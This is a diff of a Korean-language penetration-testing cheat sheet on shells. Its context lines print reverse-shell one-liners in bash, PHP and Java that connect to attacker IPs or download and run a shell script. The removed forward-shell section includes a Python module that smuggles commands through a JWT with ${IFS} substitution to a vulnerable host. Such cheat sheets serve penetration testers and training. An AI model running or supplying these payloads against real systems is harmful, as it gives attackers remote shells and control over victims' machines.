@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>포워드 셸
-
-RCE를 사용할 수 있지만 방화벽, NAT 또는 아웃바운드 필터링으로 리버스 셸이 차단된 경우, RCE 채널을 통한 포워드 셸로 반대화형 세션을 제공할 수 있습니다.<sup>[[12]](#references)</sup>
-
-이 용도에 권장되는 도구는 [toboggan](https://github.com/n3rada/toboggan.git)입니다. 이 도구는 명령 실행 프리미티브를 대화형 세션으로 감싸 줍니다.<sup>[[12]](#references)</sup>
-
-toboggan을 사용하려면 대상 시스템의 RCE 환경에 맞게 Python 모듈을 작성하세요. 모듈 인터페이스는 명령 출력을 반환하는 `execute(command, timeout)` 함수를 요구합니다.<sup>[[12]](#references)</sup> 예를 들어 `nix.py`라는 모듈은 다음과 같은 구조로 작성할 수 있습니다:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-현재 toboggan 명령줄 형식으로 모듈을 실행하세요.<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-그러면 대화형 세션이 시작됩니다. 기본 제공되는 Burp Suite 백엔드를 사용하려면 `toboggan --request burp_request.xml`을 사용하고, 명령 래퍼 백엔드에는 `toboggan --exec-wrapper '<command_template>'`을 사용하세요.<sup>[[12]](#references)</sup>
-
-또 다른 방법으로 `IppSec`의 포워드 셸 구현 [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell)을 사용할 수 있습니다.<sup>[[13]](#references)</sup>
-
-다음 부분을 수정해야 합니다:<sup>[[13]](#references)</sup>
-
-- 취약한 호스트의 URL
-- 페이로드의 접두사와 접미사(있는 경우)
-- 페이로드를 전송하는 방식(헤더? 데이터? 추가 정보?)
-
-그런 다음 **명령을 전송**하거나 **`upgrade` 명령**을 사용해 완전한 PTY를 얻을 수 있습니다. 구현은 약 1.3초 간격으로 출력을 폴링합니다.<sup>[[13]](#references)</sup>
+기존 RCE 채널은 작동하지만 방화벽, NAT 또는 아웃바운드 필터링으로 인해 콜백 셸이 차단되는 경우, 대신 [RCE 채널을 통한 포워드 셸](../forward-shells-over-rce.md)을 사용하세요.
 
 ## Netcat
 
@@ -202,7 +154,7 @@ php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
 <?php exec("/bin/bash -c 'bash -i >/dev/tcp/10.10.14.8/4444 0>&1'"); ?>
 ```
 
-## Java
+## <span class="translation-source-anchor" id="java"></span>자바
 
 ```bash
 r = Runtime.getRuntime()
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash 참조 매뉴얼: 리디렉션](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Bash 참조 매뉴얼: Bash 실행](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Global Socket 배포 안내](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
